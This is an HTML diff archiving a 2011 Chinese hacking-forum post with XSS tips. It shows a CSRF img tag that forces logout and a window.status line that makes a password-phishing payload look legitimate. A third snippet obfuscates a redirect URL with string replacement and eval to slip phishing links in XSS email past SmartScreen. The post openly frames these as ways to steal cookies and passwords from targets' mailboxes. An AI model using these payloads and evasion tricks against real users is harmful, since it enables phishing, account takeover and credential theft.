@@ -1,0 +1,184 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>XSS两三事(第一季) By:sH</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>XSS两三事(第一季) By:sH</h1>
+
+<div class="meta">
+
+作者：shadowhider
+
+<br>
+
+发布时间：2011-12-08 14:01:31
+
+<br>
+
+浏览：9221
+
+&nbsp;&nbsp;
+
+评论：63
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">XSS两三事(第一季) By:sH</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2011-12-08 14:01:31</span>
+<span class="meta_comments"><a href="articles-19536.html#comments">63</a></span>
+                        <span class="meta_author"><a href="members-profile-4050.html" title="shadowhider" rel="author" class="article-meta-data"><i class="fa fa-user"></i>shadowhider</a></span>
+                        <span class="meta_eyes">9221</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">XSS两三事(第一季)<br>
+<br>
+Author:ShadowHider<br>
+Email:<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="6714271f021e02491214">[email&nbsp;protected]</a><br>
+<br>
+这几天发现论坛里讨论XSS的帖子多了起来，刚好我以前也折腾过一阵子XSS，就斗胆来和大家交流分享下。<br>
+下面分享几个不算tips的tips，应该很多大牛在利用XSS时都注意到了，但我还是再写一下吧，帮大家做个备忘。 :P<br>
+<br>
+<br>
+<br>
+#1 使用img标签进行CSRF<br>
+<br>
+之前瞌睡龙兄弟在<a href="https://www.t00ls.com/thread-19431-1-2.html" target="_blank">https://www.t00ls.com/thread-19431-1-2.html</a>帖子中提到了需要利用CSRF来实现强制用户退出，在原贴中是这样写的：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1112/1112081354687525d83a950300.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1112/1112081354687525d83a950300.jpg" class="size-full visible animated" width="480px"></a></div><br>
+其实不用这么麻烦，直接用下面的类似代码就可以实现一样的效果<div id="code0"><pre><code class="xhtml">&lt;img src="https://www.t00ls.com/logging.php?action=logout&amp;formhash=1111111" /&gt;</code></pre></div>img标签使用src属性时会触发一个GET请求，我们刚好可以利用它来实现CSRF攻击。<br>
+当前浏览器中保存了用户的session的话，用户访问包含以上代码的页面就会自动退出，达到了我们的目的。<br>
+<br>
+<br>
+<br>
+<br>
+#2 钓鱼时浏览器状态栏的问题<br>
+<br>
+很多人在渗透中都热衷于先搞下目标的邮箱，各种XSS MAIL发的飞起，有偷cookies的，有钓密码的。<br>
+就拿钓密码的例子来讲，在执行payload时，有没有发现浏览器的状态栏那里略显尴尬？<br>
+呵呵，在你那段payload中加一句类似<div id="code1"><pre><code class="javascript">window.status='https://login.163.com/ppsecure/post.srf?wa=wsignin1.0...';</code></pre></div>这样的代码吧，会让整个钓鱼场景看起来会更和谐的（链接后面的...是精髓,lol）。<br>
+效果图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1112/1112081357ed62fdbd0b8e6302.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1112/1112081357ed62fdbd0b8e6302.jpg" class="size-full visible animated" width="379px"></a></div><br>
+<br>
+<br>
+<br>
+<br>
+#3 某MAIL XSS利用的一点细节<br>
+既然谈到了XSS MAIL的事，就多聊点，也是我以前遇到过的。<br>
+常搞渗透的各位牛应该知道某邮箱的cookie拿来是用不了的，所以该邮箱XSS的利用方式一般都是跳到自己的页面钓密码(当然也有直接利用ajax读邮件的)，但是直接在payload中写自己钓鱼用的链接，然后发出去，到了目标<br>
+的收件箱里，点开邮件后是这样的，不会执行我们的payload。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1112/1112081354fd68d219d4838c26.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1112/1112081354fd68d219d4838c26.jpg" class="size-full visible animated" width="480px"></a></div><br>
+不过在目标邮箱里把自己的发信箱添加成联系人之后再发就不会出现这种情况了，当然这不现实。。。<br>
+原因是SmartScreen这货会检查邮件中所附带的链接，应该是靠一种白名单机制检测，不匹配就拦。<br>
+详细的看这里吧<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.microsoft.com%2Fmscorp%2Fsafety%2Ftechnologies%2Fsenderid%2Foverview.mspx" target="_blank">http://www.microsoft.com/mscorp/safety/technologies/senderid/overview.mspx</a><br>
+貌似就是这个东西在作怪。<br>
+当然，既然这里都能执行JS了，绕过这个检测机制也就不是什么难事了，把链接混淆下就行，像下面这样：<div id="code2"><pre><code class="javascript">eval(window.location.replace('hfuckttfuckp:fuck/fuck/1fuck11.111.fuck111.11/sn123w.snt1fuck23.mafuckil.fucklivefuck.cfuckom/hofucktmailfuck.htm'.replace(/fuck/g,'')))</code></pre></div>修改好payload之后再测试，发现不会被SmartScreen拦了，打开邮件直接跳转，bingo！<br>
+<br>
+<br>
+就先写这么多吧，我是想到哪写到哪，不走大脑的，没什么逻辑，文中有什么疏漏也请各位看官轻踩，欢迎批评指正。这里只是抛砖引玉，欢迎各路神仙在下面一起交流分享。<br>
+<br>
+最后送给大家个小工具，是Fiddler的插件，不是什么神器，不是什么大杀器，使用简单，具体的自己用用看吧。<br>
+xss测试插件<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F115.com%2Ffile%2Fbhkc5yx2" target="_blank">http://115.com/file/bhkc5yx2</a><br>
+<br>
+有机会再来写第二季...<br>
+Bye~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/40/50_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4050.html"><span>shadowhider</span></a><span class="posts">36篇文章</span><span class="posts">220篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
